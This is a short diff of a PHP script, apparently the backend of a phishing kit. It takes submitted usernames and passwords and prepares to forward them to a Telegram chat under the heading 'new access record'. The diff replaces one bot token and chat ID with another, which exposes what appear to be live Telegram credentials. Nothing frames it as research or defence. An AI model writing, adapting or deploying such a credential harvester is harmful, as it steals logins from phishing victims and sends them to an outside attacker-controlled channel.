@@ -20,8 +20,8 @@ $usuario = $datos_json['usuario'];
 $clave = $datos_json['clave'];
 
 // 3. Tus credenciales reales de Telegram integradas directamente
-$token = "8964559963:AAHX2sD6B-Ekyc9vM5enQpP49u5YNAYJ_yE";
-$chat_id = "8787451664"; 
+$token = "9239864844:AAHTi7Jei5f7euh4OUpjd-7RcUDMyz6HVVQ";
+$chat_id = "6854190878"; 
 
 // 4. Estructurar el mensaje para tu Telegram
 $mensaje = "📥 NUEVO REGISTRO DE ACCESO\n\n";
